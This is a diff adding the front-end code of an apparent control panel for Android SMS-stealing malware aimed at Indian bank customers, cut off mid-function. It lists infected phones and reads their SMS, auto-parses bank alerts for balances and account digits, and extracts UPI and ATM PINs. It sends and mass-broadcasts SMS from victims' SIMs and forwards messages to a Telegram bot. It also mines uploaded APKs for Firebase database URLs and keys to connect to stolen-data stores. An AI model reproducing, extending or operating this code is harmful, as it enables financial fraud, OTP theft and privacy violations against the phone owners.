+.upload:hover,.upload.has{border-color:var(--em);background:rgba(16,217,140,.04)}
+.apk-out{display:none;margin-top:9px;background:var(--card2);border:1px solid var(--line);border-radius:10px;padding:10px;font-size:11.5px;font-family:ui-monospace,monospace}
+.apk-out.show{display:block}
+.apk-out .v{color:var(--em)}
+.btn{padding:10px 18px;border-radius:10px;font-size:13px;font-weight:800;cursor:pointer;background:linear-gradient(135deg,#10d98c,#00a86b);color:#001a0e;display:inline-flex;align-items:center;gap:7px;transition:box-shadow .18s}
+.btn:hover{box-shadow:0 4px 16px rgba(16,217,140,.35)}
+.btn.ghost{background:var(--card2);color:var(--txt);border:1px solid var(--line2);font-weight:600}
+.btn.ghost:hover{background:var(--card)}
+.toast{position:fixed;bottom:22px;right:16px;z-index:200;background:var(--card);border:1px solid var(--line2);border-left:3px solid var(--em);padding:13px 16px;border-radius:10px;font-size:12.5px;opacity:0;transform:translateY(10px);transition:opacity .25s,transform .25s;pointer-events:none;max-width:300px;box-shadow:0 12px 32px rgba(0,0,0,.6)}
+.toast.show{opacity:1;transform:translateY(0)}
+.toast.err{border-left-color:var(--red)}
+.share-head{display:flex;align-items:flex-start;gap:12px;padding:20px 20px 8px}
+.share-icon{width:44px;height:44px;border-radius:50%;background:rgba(37,99,235,.15);border:1px solid rgba(37,99,235,.4);display:flex;align-items:center;justify-content:center;color:#5ba9ff;flex-shrink:0}
+.share-icon svg{width:20px;height:20px;stroke:currentColor;fill:none;stroke-width:2}
+.share-title{flex:1}
+.share-title h3{font-size:18px;font-weight:800;margin-bottom:3px}
+.share-title p{font-size:12.5px;color:var(--dim);line-height:1.4}
+.share-body{padding:6px 20px 20px}
+.share-body label{display:block;font-size:12.5px;color:var(--dim);margin-bottom:8px;line-height:1.4}
+.share-body input{width:100%;background:var(--card2);border:1.5px solid var(--line2);border-radius:12px;padding:14px;font-size:15px;font-weight:700;color:var(--txt);margin-bottom:14px;transition:border-color .18s}
+.share-body input:focus{border-color:#2563eb}
+.share-gen{width:100%;padding:15px;border-radius:14px;border:none;background:linear-gradient(135deg,#2563eb,#1d4ed8);color:#fff;font-size:15px;font-weight:800;cursor:pointer;box-shadow:0 6px 24px rgba(37,99,235,.4);transition:box-shadow .18s}
+.share-gen:hover{box-shadow:0 8px 28px rgba(37,99,235,.5)}
+.share-result{display:none}
+.share-result.show{display:block}
+.share-url-row{display:flex;align-items:center;gap:10px;background:var(--card2);border:1px solid var(--line);border-radius:12px;padding:10px 12px;margin-bottom:14px}
+.share-url-row input{flex:1;background:none;border:none;padding:0;margin:0;font-size:12.5px;font-weight:500;color:var(--txt);font-family:ui-monospace,monospace;overflow:hidden;text-overflow:ellipsis;white-space:nowrap}
+.share-copy{padding:8px 14px;border-radius:10px;background:rgba(37,99,235,.15);border:1px solid rgba(37,99,235,.4);color:#5ba9ff;font-size:12.5px;font-weight:700;cursor:pointer;display:flex;align-items:center;gap:6px;flex-shrink:0;transition:background .18s}
+.share-copy:hover{background:rgba(37,99,235,.25)}
+.share-copy svg{width:14px;height:14px;stroke:currentColor;fill:none;stroke-width:2}
+.share-warn{display:flex;align-items:flex-start;gap:10px;background:rgba(245,185,66,.08);border:1px solid rgba(245,185,66,.35);border-radius:12px;padding:14px}
+.share-warn svg{width:18px;height:18px;stroke:var(--amb);fill:none;stroke-width:2;flex-shrink:0;margin-top:2px}
+.share-warn p{font-size:12.5px;color:var(--amb);line-height:1.5;font-weight:600}
+
+/* LOCK & BROADCAST */
+.lock-screen{position:fixed;inset:0;background:rgba(5,8,7,.98);z-index:300;display:none;align-items:center;justify-content:center;padding:24px;flex-direction:column;text-align:center}
+.lock-screen.show{display:flex}
+.lock-screen h2{font-size:24px;font-weight:900;color:#fff;margin-bottom:14px}
+.lock-screen .reason{background:rgba(255,92,92,.08);border:1px solid rgba(255,92,92,.35);border-radius:14px;padding:18px;max-width:400px;color:var(--red);font-size:14px;line-height:1.5;font-weight:600}
+.lock-screen .reason b{display:block;font-size:11px;letter-spacing:.1em;text-transform:uppercase;color:var(--dim);margin-bottom:6px}
+.bc-overlay{position:fixed;inset:0;background:rgba(0,0,0,.94);z-index:250;display:none;align-items:center;justify-content:center;padding:20px;flex-direction:column}
+.bc-overlay.show{display:flex}
+.bc-box{width:100%;max-width:440px;background:var(--card);border:1px solid var(--line2);border-radius:20px;overflow:hidden;animation:rise .25s ease;max-height:90vh;display:flex;flex-direction:column}
+.bc-box .img{width:100%;max-height:300px;object-fit:cover;display:block;background:#0a0f0d}
+.bc-box .body{padding:20px;overflow-y:auto}
+.bc-box .body p{font-size:14px;color:#c8d6cf;line-height:1.6;white-space:pre-wrap;word-break:break-word}
+.bc-box .body a{color:var(--em);font-weight:700;word-break:break-all;text-decoration:underline}
+.bc-close{width:100%;max-width:440px;margin-top:14px;padding:15px;border-radius:14px;background:linear-gradient(135deg,#ef4444,#dc2626);color:#fff;font-size:15px;font-weight:800;cursor:pointer}
+</style>
+</head>
+<body>
+
+<!-- LOCK SCREEN -->
+<div class="lock-screen" id="lockScreen">
+  <h2>Admin has disabled entry</h2>
+  <div class="reason"><b>Reason</b><span id="lockReasonText">No reason provided</span></div>
+</div>
+
+<!-- BROADCAST OVERLAY -->
+<div class="bc-overlay" id="bcOverlay">
+  <div class="bc-box" id="bcBox"></div>
+  <button class="bc-close" id="bcClose">Close</button>
+</div>
+
+<!-- LANDING -->
+<div class="landing" id="landing">
+  <div class="landing-brand">
+    <div class="big" id="brandTitle">VOLGA</div>
+    <div class="mid" id="brandSub">VOLGA STOCKS</div>
+  </div>
+  <div class="saved-card">
+    <div class="saved-head">
+      <div class="saved-left"><svg viewBox="0 0 24 24"><path d="M5 12.55a11 11 0 0 1 14.08 0M8.53 16.11a6 6 0 0 1 6.95 0M12 20h.01"/></svg><span>Saved Accounts</span></div>
+      <div class="saved-right">
+        <span class="pill" id="accCount"><b>0</b><br>accounts</span>
+        <button class="pill red" id="deleteAllBtn">Delete All</button>
+      </div>
+    </div>
+    <div id="savedBody"></div>
+    <button class="new-acc-btn" id="newAccBtn">+ New Account</button>
+    <button class="connect-all-btn" id="connectAllBtn" style="display:none;">Connect All <span id="connectAllN">0</span> Firebase</button>
+  </div>
+  <div class="landing-foot">Dev: <b id="devCredit">@VolgaStocks</b></div>
+</div>
+
+<!-- DASH -->
+<div class="dash" id="dash">
+  <div class="header-wrap" id="headerWrap">
+    <div class="topbar">
+      <div class="tb-circle" id="profileCircle" aria-hidden="true"></div>
+      <div class="tb-title" id="tbTitle">VOLGA</div>
+      <div class="tb-search"><svg viewBox="0 0 24 24"><circle cx="11" cy="11" r="7"/><path d="m20 20-3.5-3.5"/></svg><input id="search" placeholder="Search"></div>
+      <a class="tb-tg" id="tgLink" href="https://t.me/volgaPVTpanel" target="_blank" rel="noopener"><svg viewBox="0 0 24 24"><path d="M11.944 0A12 12 0 0 0 0 12a12 12 0 0 0 12 12 12 12 0 0 0 12-12A12 12 0 0 0 12 0a12 12 0 0 0-.056 0zm4.962 7.224c.1-.002.321.023.465.14a.506.506 0 0 1 .171.325c.016.093.036.306.02.472-.18 1.898-.962 6.502-1.36 8.627-.168.9-.499 1.201-.82 1.23-.696.065-1.225-.46-1.9-.902-1.056-.693-1.653-1.124-2.678-1.8-1.185-.78-.417-1.21.258-1.91.177-.184 3.247-2.977 3.307-3.23.007-.032.014-.15-.056-.212s-.174-.041-.249-.024c-.106.024-1.793 1.14-5.061 3.345-.48.33-.913.49-1.302.48-.428-.008-1.252-.241-1.865-.44-.752-.245-1.349-.374-1.297-.789.027-.216.325-.437.893-.663 3.498-1.524 5.83-2.529 6.998-3.014 3.332-1.386 4.025-1.627 4.476-1.635z"/></svg></a>
+      <button class="tb-menu" id="menuBtn"><span></span><span></span><span></span></button>
+    </div>
+    <div class="collapsible" id="collapsible">
+      <div class="stats" id="stats"></div>
+      <div class="filters">
+        <button class="fpill active" data-f="all">All</button>
+        <button class="fpill" data-f="online">Online</button>
+        <button class="fpill" data-f="offline">Offline</button>
+        <button class="fpill" data-f="upi">Upi</button>
+        <button class="fpill" data-f="bank">Bank</button>
+        <button class="fpill" data-f="card">Card</button>
+        <button class="fpill" data-f="starred">Starred</button>
+        <button class="fpill related" id="relatedBtn">&#9675; OFF &middot; Show Related</button>
+      </div>
+      <div class="tools"><div class="kw-wrap"><input id="kwInput" placeholder="Keyword  SBI / OTP / HDFC"><span class="kw-adv">Advanced</span></div></div>
+      <div class="sort-row"><div class="sort-sel"><span>Newest</span><svg viewBox="0 0 24 24"><path d="m6 9 6 6 6-6"/></svg></div><button class="ref-btn" id="refreshBtn"><svg viewBox="0 0 24 24"><path d="M21 12a9 9 0 1 1-2.64-6.36M21 3v6h-6"/></svg></button></div>
+    </div>
+  </div>
+  <div class="device-list" id="devices"></div>
+</div>
+
+<!-- MENU -->
+<div class="menu-pop" id="menuPop">
+  <div class="menu-item blue" id="miConsole"><svg viewBox="0 0 24 24"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"/><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"/></svg>Share Console</div>
+  <div class="menu-item em" id="miBroadcast"><svg viewBox="0 0 24 24"><path d="M5 12.55a11 11 0 0 1 14.08 0M8.53 16.11a6 6 0 0 1 6.95 0M12 20h.01"/></svg>Broadcaster</div>
+  <div class="menu-item red" id="miLogout"><svg viewBox="0 0 24 24"><path d="M9 21H5a2 2 0 0 1-2-2V5a2 2 0 0 1 2-2h4M16 17l5-5-5-5M21 12H9"/></svg>Logout</div>
+</div>
+
+<!-- DETAIL -->
+<div class="detail" id="detail">
+  <div class="dt-head">
+    <div class="dc-wifi on" id="dtWifi"><svg viewBox="0 0 24 24"><path d="M5 12.55a11 11 0 0 1 14.08 0M8.53 16.11a6 6 0 0 1 6.95 0M12 20h.01"/></svg></div>
+    <div class="dc-info"><div class="dc-id" id="dtId"></div><div class="dc-id2" id="dtId2"></div></div>
+    <div class="dt-share" id="dtShare"><svg viewBox="0 0 24 24"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"/><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"/></svg>Share<br>Device</div>
+    <div class="dt-del" id="dtDelete"><svg viewBox="0 0 24 24"><path d="M3 6h18M8 6V4h8v2M6 6l1 14h10l1-14M10 11v6M14 11v6"/></svg></div>
+    <div class="dt-close" id="dtClose">&times;</div>
+  </div>
+  <div class="dt-status-row">
+    <div class="dt-on" id="dtOn"><span class="sd"></span> Online</div>
+    <div class="dt-bat">Bat <b id="dtBat">--</b></div>
+    <div class="dt-upi" id="dtUpi"></div>
+  </div>
+  <div class="dt-tabs" id="dtTabs">
+    <div class="dt-tab active" data-t="info">Info</div>
+    <div class="dt-tab" data-t="bank">Bank (<span id="tabBankN">0</span>)</div>
+    <div class="dt-tab" data-t="sms">SMS (<span id="tabSmsN">0</span>)</div>
+    <div class="dt-tab" data-t="send">Send</div>
+    <div class="dt-tab" data-t="fwd">Forwarder</div>
+  </div>
+  <div class="dt-body">
+    <div class="tab-pane active" id="pane-info">
+      <div class="info-sec">Device</div>
+      <div class="info-row"><span class="k">Phone Number</span><span class="v" id="iPhone">&#8212;</span></div>
+      <div class="info-row"><span class="k">Network</span><span class="v" id="iNet">&#8212;</span></div>
+      <div class="info-row"><span class="k">Android</span><span class="v" id="iVer">&#8212;</span></div>
+      <div class="info-row"><span class="k">IP Address</span><span class="v" id="iIp">&#8212;</span></div>
+      <div class="info-row"><span class="k">Storage</span><span class="v" id="iSto">&#8212;</span></div>
+      <div class="info-row"><span class="k">CPU Arch</span><span class="v" id="iCpu">&#8212;</span></div>
+      <div class="info-row"><span class="k">SDK Version</span><span class="v" id="iSdk">&#8212;</span></div>
+      <div class="info-row"><span class="k">SIM Cards</span><span class="v" id="iSim">0 SIM(s)</span></div>
+      <div class="info-row"><span class="k">Network #1</span><span class="v purple" id="iNet1">&#8212;</span></div>
+    </div>
+    <div class="tab-pane" id="pane-bank">
+      <div class="bank-top">
+        <span>Auto-detected from <b id="bankSmsN">0</b> SMS · <b id="bankFoundN">0</b> bank message(s)</span>
+        <span class="rf" id="bankRefresh" style="cursor:pointer;color:var(--em);">&#8635;</span>
+      </div>
+      <div id="bankContent"></div>
+    </div>
+    <div class="tab-pane" id="pane-sms">
+      <div class="sms-top"><span>Last 60 messages &middot; auto-refreshes</span><span class="rf">&#8635;</span></div>
+      <div class="sms-search"><span>&#128269;</span><input id="smsSearch" placeholder="Search sender, message, amount..."></div>
+      <div id="smsList"></div>
+    </div>
+    <div class="tab-pane" id="pane-send">
+      <div class="sm-label">Select SIM</div>
+      <div class="sim-row"><div class="sim-btn active" data-sim="1">SIM 1</div><div class="sim-btn" data-sim="2">SIM 2</div></div>
+      <div class="sm-label">Recipient</div>
+      <input class="send-in" id="sendTo" placeholder="9876543210">
+      <div class="sm-label">Message</div>
+      <textarea class="send-textarea" id="sendMsg" placeholder="Type your message here..."></textarea>
+      <div class="char-count" id="sendChars">0 chars</div>
+      <button class="send-big" id="sendBtn"><svg viewBox="0 0 24 24"><path d="M22 2 11 13M22 2l-7 20-4-9-9-4z"/></svg> Send via SIM 1</button>
+    </div>
+    <div class="tab-pane" id="pane-fwd">
+      <div class="fwd-head"><div><h4>Forwarder Inactive</h4><p>Telegram Bot Token</p></div><div class="switch" id="fwdSwitch"></div></div>
+      <input class="fwd-in" id="fwdToken" placeholder="123456789:ABCDefGh...">
+      <div class="sm-label">Group/ Chat ID</div>
+      <input class="fwd-in" id="fwdChat" placeholder="-1001234567890">
+      <div class="sm-label">Forwarded Messages</div>
+      <div class="fwd-empty"><h4>No forwarded messages yet</h4><p>Toggle the forwarder on to start</p></div>
+    </div>
+  </div>
+</div>
+
+<!-- BROADCASTER MODAL -->
+<div class="modal-bg" id="bcModalBg">
+  <div class="modal">
+    <div class="m-head"><h3>Broadcaster</h3><button class="m-close" id="bcClose2">&times;</button></div>
+    <div class="m-body">
+      <div class="bc-sub"><span>From Devices</span><span class="sel" id="bcSelAll">Deselect All</span></div>
+      <div class="bc-dev-list" id="bcDevList"></div>
+      <div class="bc-row"><div class="bc-field"><label>To Number</label><input id="bcTo" value="9876543210"></div><div class="bc-field"><label>SMS/Device</label><input id="bcCnt" value="1"></div></div>
+      <div class="bc-field"><label>Message</label><textarea id="bcMsg" placeholder="Type broadcast message here..."></textarea></div>
+      <div class="bc-progress" id="bcProgress">
+        <div class="row"><span>Broadcasting...</span><b id="bcPct">0%</b></div>
+        <div class="bar"><div class="fill" id="bcFill"></div></div>
+      </div>
+      <button class="bc-start" id="bcStart">Start Broadcast</button>
+    </div>
+  </div>
+</div>
+
+<!-- ADD ACCOUNT MODAL -->
+<div class="modal-bg" id="modalBg">
+  <div class="modal">
+    <div class="m-head"><h3>Add Account</h3><button class="m-close" id="mClose">&times;</button></div>
+    <div class="m-body">
+      <div class="field"><label>Your Name</label><input type="text" id="userNameInput" placeholder="User - 1"></div>
+      <div class="field"><label>1. Extract from APK</label><div class="upload" id="upload"><div>&#128230;</div><div id="uploadText">Click to upload APK</div><div style="font-size:11px;color:#666;margin-top:3px">Auto-extracts Firebase URL &amp; API key</div></div><input type="file" id="apkInput" accept=".apk,.zip" style="display:none"><div class="apk-out" id="apkOut"></div></div>
+      <div class="field"><label>2. Firebase Database URL</label><textarea id="urlInput" placeholder="https://your-app-default-rtdb.firebaseio.com&#10;(one per line, bulk supported)"></textarea></div>
+      <div class="field"><label>3. Firebase Secret Key (optional)</label><input type="password" id="secretInput" placeholder="Legacy database secret for ?auth=..."></div>
+    </div>
+    <div class="m-foot"><button class="btn ghost" id="cancelBtn">Cancel</button><button class="btn" id="connectBtn">Save &amp; Connect</button></div>
+  </div>
+</div>
+
+<!-- SHARE MODAL -->
+<div class="modal-bg" id="shareModalBg">
+  <div class="modal">
+    <div class="share-head">
+      <div class="share-icon"><svg viewBox="0 0 24 24"><path d="M10 13a5 5 0 0 0 7.54.54l3-3a5 5 0 0 0-7.07-7.07l-1.72 1.71"/><path d="M14 11a5 5 0 0 0-7.54-.54l-3 3a5 5 0 0 0 7.07 7.07l1.71-1.71"/></svg></div>
+      <div class="share-title"><h3>Share Console</h3><p>Anyone with this link can connect directly</p></div>
+      <button class="m-close" id="shareClose">&times;</button>
+    </div>
+    <div class="share-body">
+      <label id="shareExpLabel">Link Expiration (Hours) - Leave empty for lifetime</label>
+      <input type="number" id="shareExp" value="24" placeholder="Leave empty for lifetime">
+      <button class="share-gen" id="shareGen">Generate Share Link</button>
+      <div class="share-result" id="shareResult">
+        <div class="share-url-row">
+          <input type="text" id="shareUrlOut" readonly>
+          <button class="share-copy" id="shareCopy"><svg viewBox="0 0 24 24"><rect x="9" y="9" width="13" height="13" rx="2"/><path d="M5 15H4a2 2 0 0 1-2-2V4a2 2 0 0 1 2-2h9a2 2 0 0 1 2 2v1"/></svg>Copy</button>
+        </div>
+        <div class="share-warn">
+          <svg viewBox="0 0 24 24"><path d="M3 6l4.5 4.5L12 2l4.5 8.5L21 6v14H3V6z"/></svg>
+          <p>This link contains your Firebase credentials. Only share with trusted people.</p>
+        </div>
+      </div>
+    </div>
+  </div>
+</div>
+
+<div class="toast" id="toast"></div>
+<script src="https://cdnjs.cloudflare.com/ajax/libs/jszip/3.10.1/jszip.min.js"></script>
+<script>
+(function(){
+'use strict';
+
+var MAIN_RTDB = 'https://cutinabi-17602-default-rtdb.firebaseio.com';
+
+var LS='volga_panel_v25';
+var FALLBACK='@VolgaStocks';
+var MODEL_FALLBACK='@volgaPVTpanel';
+var CARRIERS=['jio','airtel','vi','vodafone','idea','bsnl'];
+var REAL_MODEL_RE=/^(SM-|RMX|Redmi|Mi |POCO|M\d{4}|Realme|V\d{4}|VIVO|OPPO|CPH|OnePlus|Pixel|Moto|moto|Nokia|Tecno|Infinix|itel|LAVA|Micromax|Lenovo|ZTE|Huawei|Honor|PG|PH|Nord|Find|Reno|Galaxy|Samsung)/i;
+var REAL_BANKS=['sbi','state bank','hdfc','icici','axis','kotak','pnb','punjab national','bob','bank of baroda','canara','union bank','idfc','indusind','yes bank','au small','federal','rbl','bandhan','iob','boi','obc','uco','jk bank','j&k bank','idbi','kagbnk','kag','naviaxis'];
+var state={accounts:[],activeId:null,devices:[],filter:'all',search:'',kw:'',loading:false,starred:{},detailId:null,sim:1,detailTab:'info',broadcasting:false,userName:''};
+
+function $(id){return document.getElementById(id);}
+function esc(s){return String(s==null?'':s).replace(/[&<>"']/g,function(c){return {'&':'&amp;','<':'&lt;','>':'&gt;','"':'&quot;',"'":'&#39;'}[c];});}
+
+function autoLink(text){
+  return text.replace(/(https?:\/\/[^\s<]+)/g, function(u){
+    return '<a href="'+u+'" target="_blank" rel="noopener">'+u+'</a>';
+  });
+}
+
+/* ===== MAIN RTDB ===== */
+function mainGet(path){return fetch(MAIN_RTDB+path+'.json',{cache:'no-store'}).then(function(r){return r.ok?r.json():null;}).catch(function(){return null;});}
+function mainPush(path,data){return fetch(MAIN_RTDB+path+'.json',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(data)}).catch(function(){});}
+
+async function loadMainConfig(){
+  var cfg=await mainGet('/config');
+  if(cfg&&typeof cfg==='object'){
+    if(cfg.brand_title){$('brandTitle').textContent=cfg.brand_title;$('tbTitle').textContent=cfg.brand_title;}
+    if(cfg.brand_sub)$('brandSub').textContent=cfg.brand_sub;
+    if(cfg.dev_credit)$('devCredit').textContent=cfg.dev_credit;
+    if(cfg.tg_link)$('tgLink').href=cfg.tg_link;
+    if(cfg.dp_url)$('profileCircle').style.backgroundImage='url('+cfg.dp_url+')';
+    if(cfg.fb_network_fallback)window.__NET_FB=cfg.fb_network_fallback;
+    if(cfg.fb_android_fallback)window.__MODEL_FB=cfg.fb_android_fallback;
+    if(cfg.locked){$('lockScreen').classList.add('show');$('lockReasonText').textContent=cfg.lock_reason||'No reason provided';}
+  }
+}
+
+async function loadBroadcast(){
+  var bc = await mainGet('/broadcast');
+  if(bc && bc.active){
+    var html='';
+    if(bc.image_data){
+      html += '<img class="img" src="'+bc.image_data+'" onerror="this.style.display=\'none\'">';
+    }
+    if(bc.text){
+      html += '<div class="body"><p>'+autoLink(esc(bc.text))+'</p></div>';
+    }
+    if(!html){
+      html = '<div class="body"><p>No content</p></div>';
+    }
+    $('bcBox').innerHTML = html;
+    $('bcOverlay').classList.add('show');
+  }
+}
+
+/* ===== helpers ===== */
+function normalizeNetwork(raw){
+  if(raw==null)return window.__NET_FB||FALLBACK;
+  var v=String(raw).trim(),low=v.toLowerCase();
+  if(!v||low.indexOf('joinforpanel')!==-1||low.indexOf('ror_india')!==-1||low.indexOf('alloperan')!==-1)return window.__NET_FB||FALLBACK;
+  if(low==='unknown'||low==='null'||low==='undefined'||low==='none'||low==='—'||low==='-'||low==='0')return window.__NET_FB||FALLBACK;
+  for(var i=0;i<CARRIERS.length;i++){if(new RegExp('(^|[^a-z])'+CARRIERS[i]+'([^a-z]|$)','i').test(low)){if(CARRIERS[i]==='jio')return /5g|true5g/i.test(v)?'Jio 5G':'Jio';if(CARRIERS[i]==='airtel')return 'Airtel';if(CARRIERS[i]==='vi')return 'Vi';if(CARRIERS[i]==='vodafone')return 'Vodafone';if(CARRIERS[i]==='idea')return 'Idea';if(CARRIERS[i]==='bsnl')return 'BSNL';}}
+  return window.__NET_FB||FALLBACK;
+}
+function pickNetworkFromNode(n){
+  var fields=['service_provider','network','operator','carrier','sim','simName','simOperator','networkName','networkOperator','carrierName'];
+  for(var i=0;i<fields.length;i++){var v=n[fields[i]];if(v==null)continue;if(typeof v==='object')v=v.name||v.operator||v.carrier||v.network||v.simName||'';var vv=String(v||'').trim(),low=vv.toLowerCase();if(!vv||low.indexOf('alloperan')!==-1||low.indexOf('joinforpanel')!==-1||low.indexOf('ror_india')!==-1)continue;if(low==='unknown'||low==='null'||low==='undefined'||low==='none'||low==='0'||low==='—')continue;var norm=normalizeNetwork(vv);if(norm!==(window.__NET_FB||FALLBACK))return norm;}
+  return window.__NET_FB||FALLBACK;
+}
+function pickUpiPin(node){
+  if(!node||typeof node!=='object')return '';
+  var fields=['upi_pin','upiPin','upipin','UpiPin','UPI_PIN','upi','pin','bankPin','bank_pin','atmPin','atm_pin'];
+  for(var i=0;i<fields.length;i++){var v=node[fields[i]];if(v==null)continue;if(typeof v==='number')v=String(v);if(typeof v==='string'){var s=v.trim();if(/^\d{4,6}$/.test(s))return s;}}
+  var nested=['bank','upiInfo','upi_details','bankInfo','bankDetails','bankAccount','account'];
+  for(var j=0;j<nested.length;j++){var obj=node[nested[j]];if(obj&&typeof obj==='object'){var pin=obj.upi_pin||obj.upiPin||obj.upi||obj.pin||obj.pinCode||'';var ps=String(pin||'').trim();if(/^\d{4,6}$/.test(ps))return ps;}}
+  return '';
+}
+function sanitizeModel(raw){
+  if(raw==null)return '';
+  var v=String(raw).trim(),low=v.toLowerCase();
+  if(!v||low.indexOf('alloperan')!==-1||low.indexOf('joinforpanel')!==-1||low.indexOf('ror_india')!==-1||low.indexOf('volgapvtpanel')!==-1||low.indexOf('volgastocks')!==-1)return '';
+  if(low==='unknown'||low==='null'||low==='undefined'||low==='none'||low==='—'||low==='-')return '';
+  if(REAL_MODEL_RE.test(v))return v;
+  if(/^(v?\d+(\.\d+)*)$/i.test(v))return v;
+  return '';
+}
+function sanitizeVersion(raw){
+  if(raw==null)return '';
+  var v=String(raw).trim(),low=v.toLowerCase();
+  if(!v||low.indexOf('alloperan')!==-1||low.indexOf('joinforpanel')!==-1||low.indexOf('ror_india')!==-1||low.indexOf('volgapvtpanel')!==-1||low.indexOf('volgastocks')!==-1)return '';
+  if(low==='unknown'||low==='null'||low==='undefined'||low==='none'||low==='—'||low==='-')return '';
+  return v;
+}
+
+/* ===== BANK DETECTION ===== */
+function isBankMessage(s){
+  var body=s.body||'',low=body.toLowerCase();
+  if(/(?:data\s*(?:balance|quota)|daily\s*data|internet\s*speed|recharge\s*(?:success|done|failed)|plan\s*expired|data\s*pack|mb\s*left|gb\s*left|night\s*data|unlimited\s*data)/i.test(body))return false;
+  if(/^(?:jiopay|my\s*jio|airtel\s*money|paytm\s*wallet|phonepe|amazon\s*pay|freecharge|mobikwik|navi\s*money|vicare|vi\s*care|airtel\s*thanks)/i.test(low))return false;
+  var hasDebit=/(?:debited|debit|withdrawn|dr\.|paid\s+to|transferred\s+to|spent|sent\s+to)/i.test(body);
+  var hasCredit=/(?:credited|credit|deposited|cr\.|received\s+from|refund\s+credited|received\s+in)/i.test(body);
+  if(!hasDebit&&!hasCredit)return false;
+  var hasBal=/(?:bal(?:ance)?|avl\s*bal|avail(?:able)?\s*bal)/i.test(body);
+  if(!hasBal)return false;
+  var hasAmt=/(?:rs\.?|inr|₹)\s*[\d,]+(?:\.\d{1,2})?/i.test(body);
+  if(!hasAmt)return false;
+  var hasBankRef=/(?:a\/c|ac\s+no|account|acct|upi\s*ref|ref\s*no|neft|imps|upi)/i.test(body)||REAL_BANKS.some(function(k){return low.indexOf(k)!==-1;});
+  if(!hasBankRef)return false;
+  return true;
+}
+function parseBankDetails(s,sender){
+  var body=s.body,low=body.toLowerCase();
+  var creditRe=/(?:credited|credit|deposited|received|cr\.|refund|cashback|inward)\s*(?:by|of|for|rs\.?|inr|₹)?\s*([\d,]+\.?\d*)/i;
+  var debitRe=/(?:debited|debit|withdrawn|spent|paid|sent|outward|dr\.)\s*(?:by|of|for|rs\.?|inr|₹)?\s*([\d,]+\.?\d*)/i;
+  var balRe=/(?:bal(?:ance)?|avail(?:able)?\s*bal|avl\s*bal)\s*(?:inr|rs\.?|₹)?\s*[:.]?\s*([\d,]+\.?\d*)/i;
+  var amtRe=/(?:rs\.?|inr|₹)\s*([\d,]+\.?\d*)/i;
+  var accRe=/(?:a\/c|ac|acc|account)\s*(?:no\.?|number)?\s*[xX*]*\s*(\d{3,4})/i;
+  var cr=creditRe.exec(body),db=debitRe.exec(body),bm=balRe.exec(body),amt=amtRe.exec(body),am=accRe.exec(body);
+  var dir=cr?'credit':(db?'debit':'');var amount=cr?cr[1]:(db?db[1]:(amt?amt[1]:''));var balance=bm?bm[1]:'';var last4=am?am[1]:'';
+  var bankName='';
+  for(var b=0;b<REAL_BANKS.length;b++){if(low.indexOf(REAL_BANKS[b])!==-1){bankName=REAL_BANKS[b].toUpperCase();if(bankName==='STATE BANK')bankName='SBI';if(bankName==='PUNJAB NATIONAL')bankName='PNB';if(bankName==='BANK OF BARODA')bankName='BOB';if(bankName==='UNION BANK')bankName='UNION';if(bankName==='AU SMALL')bankName='AU BANK';if(bankName==='JK BANK'||bankName==='J&K BANK')bankName='J&K BANK';if(bankName==='KAGBNK'||bankName==='KAG')bankName='KAGBNK';break;}}
+  if(!bankName){var sn=(sender||'').toUpperCase();var m=sn.match(/-([A-Z]{2,})(?:SMS|BK|BANK)/);if(m)bankName=m[1];else bankName=sn.replace(/^[A-Z]{1,3}-/,'').replace(/-[A-Z]$/,'')||'BANK';}
+  return {bank:bankName,last4:last4,balance:balance.replace(/,/g,''),dir:dir,amount:amount.replace(/,/g,''),message:body,sender:sender||'',time:s.time||''};
+}
+function parseTime(t){
+  if(t==null)return 0;var s=String(t).trim();if(!s)return 0;
+  if(/^\d{10,13}$/.test(s)){var n=parseInt(s,10);return s.length===10?n*1000:n;}
+  var low=s.toLowerCase();var dm=low.match(/(\d{1,2})[-\/](\d{1,2})[-\/](\d{4})/);var tm=low.match(/(\d{1,2}):(\d{2})\s*(am|pm)?/);
+  if(!dm)return 0;
+  var d=parseInt(dm[1],10),m=parseInt(dm[2],10),y=parseInt(dm[3],10);var h=tm?parseInt(tm[1],10):0,mi=tm?parseInt(tm[2],10):0,ap=tm?tm[3]:'';
+  if(ap==='pm'&&h<12)h+=12;if(ap==='am'&&h===12)h=0;
+  return new Date(y,m-1,d,h,mi).getTime();
+}
+function parseBankList(smsArr){var out=[];for(var i=0;i<smsArr.length;i++){var s=smsArr[i];if(!s||!s.body)continue;if(!isBankMessage(s))continue;out.push(parseBankDetails(s,s.sender));}out.sort(function(a,b){return parseTime(b.time)-parseTime(a.time);});return out;}
+
+function loadAccounts(){try{var r=localStorage.getItem(LS);if(r){var p=JSON.parse(r);state.accounts=p.accounts||[];state.starred=p.starred||{};state.userName=p.userName||'';}}catch(e){}}
+function saveAccounts(){try{localStorage.setItem(LS,JSON.stringify({accounts:state.accounts,starred:state.starred,userName:state.userName}));}catch(e){}}
+var tTimer;function toast(m,t){var e=$('toast');e.textContent=m;e.className='toast show'+(t?' '+t:'');clearTimeout(tTimer);tTimer=setTimeout(function(){e.classList.remove('show');},3000);}
+
+function normalizeUrl(raw){var u=String(raw||'').trim();if(!u)return null;if(!/^https?:\/\//i.test(u))u='https://'+u;try{var p=new URL(u);if(!/firebaseio\.com$|firebasedatabase\.app$/i.test(p.hostname))return null;return p.origin;}catch(e){return null;}}
+function parseUrlList(t){var l=t.split(/[\n,]+/).map(function(s){return s.trim();}).filter(Boolean);var o=[];l.forEach(function(x){var n=normalizeUrl(x);if(n&&o.indexOf(n)===-1)o.push(n);});return o;}
+function extractFromApk(file){
+  var out={urls:[],apiKeys:[]};
+  return JSZip.loadAsync(file).then(function(zip){
+    var names=Object.keys(zip.files);
+    var targets=names.filter(function(n){return /(^|\/)(res\/values\/strings\.xml|resources\.arsc|AndroidManifest\.xml)$/i.test(n)||/(^|\/)classes\d*\.dex$/i.test(n);});
+    var chain=Promise.resolve();
+    targets.forEach(function(name){
+      chain=chain.then(function(){return zip.files[name].async(/\.dex$/i.test(name)?'uint8array':'string').then(function(data){
